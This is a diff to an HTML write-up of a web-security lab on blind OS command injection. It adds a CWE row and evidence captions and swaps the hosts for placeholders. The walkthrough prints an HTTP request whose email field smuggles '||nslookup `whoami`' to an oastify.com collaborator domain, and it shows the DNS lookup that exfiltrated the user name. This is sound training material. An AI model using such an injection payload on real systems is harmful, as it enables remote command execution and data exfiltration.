@@ -297,6 +297,10 @@
 <td style="text-align: left;">Injection / OS Command Injection (OWASP A03:2021)</td>
 </tr>
 <tr>
+<td style="text-align: left;"><strong>CWE</strong></td>
+<td style="text-align: left;">CWE-78 (OS Command Injection)</td>
+</tr>
+<tr>
 <td style="text-align: left;"><strong>Difficulty</strong></td>
 <td style="text-align: left;">Practitioner</td>
 </tr>
@@ -314,7 +318,7 @@
 </tr>
 </tbody>
 </table>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261218133605.png" /></p>
+<p><img alt="Evidence 1 — Lab 14: Blind OS Command Injection (OOB Exfiltration)" src="../images/Pasted%20image%2020261218133605.png" /></p>
 <h3 id="attack-chain-summary">Attack Chain Summary</h3>
 <ol>
 <li><strong>Feature Reconnaissance</strong>: Explored the application and located the <strong>Submit Feedback</strong> form (<code>POST /feedback/submit</code>), hypothesizing that the <code>email</code> field might be passed to a backend mail command.</li>
@@ -335,26 +339,26 @@
 <h2 id="3-exploitation-walkthrough">3. Exploitation Walkthrough</h2>
 <h3 id="31-identifying-the-feedback-submission-vector">3.1 Identifying the Feedback Submission Vector</h3>
 <p>Upon accessing the target web server, we reviewed its functionality and navigated to the <strong>Feedback</strong> submission page.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222000248.png" /></p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222000353.png" /></p>
+<p><img alt="Evidence 2 — Lab 14: Blind OS Command Injection (OOB Exfiltration)" src="../images/Pasted%20image%2020261222000248.png" /></p>
+<p><img alt="Evidence 3 — Lab 14: Blind OS Command Injection (OOB Exfiltration)" src="../images/Pasted%20image%2020261222000353.png" /></p>
 <p>Submitting a test feedback form allowed us to capture <code>POST /feedback/submit</code> in Burp Suite Proxy and send it to Repeater.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222000510.png" /></p>
+<p><img alt="Evidence 4 — Lab 14: Blind OS Command Injection (OOB Exfiltration)" src="../images/Pasted%20image%2020261222000510.png" /></p>
 <h3 id="32-injecting-the-oob-nslookup-payload">3.2 Injecting the OOB <code>nslookup</code> Payload</h3>
 <p>In Burp Repeater, we modified the <code>email</code> parameter to append a shell command separator (<code>||</code>) and <code>nslookup</code> with command substitution for <code>whoami</code> targeting our Burp Collaborator domain:</p>
 <pre><code class="language-http">POST /feedback/submit HTTP/2
-Host: &lt;lab-instance&gt;.web-security-academy.net
+Host: &lt;TARGET_HOST&gt;
 Cookie: session=&lt;SESSION_TOKEN&gt;
 Content-Type: application/x-www-form-urlencoded
 
-csrf=&lt;CSRF_TOKEN&gt;&amp;name=username&amp;email=email%40gmail.com||nslookup+`whoami`.lxmm6wfz6nt9ytn4hqqmpc4nqew8kz8o.oastify.com||&amp;subject=subject&amp;message=message.
+csrf=&lt;CSRF_TOKEN&gt;&amp;name=username&amp;email=email%40gmail.com||nslookup+`whoami`.&lt;COLLABORATOR_DOMAIN&gt;.oastify.com||&amp;subject=subject&amp;message=message.
 </code></pre>
 <h3 id="33-capturing-whoami-output-in-burp-collaborator">3.3 Capturing <code>whoami</code> Output in Burp Collaborator</h3>
 <p>Polling <strong>Burp Collaborator</strong> revealed an incoming DNS type-A lookup containing the executed <code>whoami</code> result as the subdomain prefix:</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222000755.png" /></p>
-<pre><code class="language-text">The Collaborator server received a DNS lookup of type A for the domain name peter-kaWj9i.lxmm6wfz6nt9ytn4hqqmpc4nqew8kz8o.oastify.com.
+<p><img alt="Evidence 5 — Lab 14: Blind OS Command Injection (OOB Exfiltration)" src="../images/Pasted%20image%2020261222000755.png" /></p>
+<pre><code class="language-text">The Collaborator server received a DNS lookup of type A for the domain name peter-kaWj9i.&lt;COLLABORATOR_DOMAIN&gt;.oastify.com.
 </code></pre>
 <p>Thus, the server OS user was confirmed to be <code>peter-kaWj9i</code>, proving blind out-of-band RCE.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222000837.png" /></p>
+<p><img alt="Evidence 6 — Lab 14: Blind OS Command Injection (OOB Exfiltration)" src="../images/Pasted%20image%2020261222000837.png" /></p>
 <hr />
 <h2 id="4-business-impact-amp-risk-assessment">4. Business Impact &amp; Risk Assessment</h2>
 <ul>
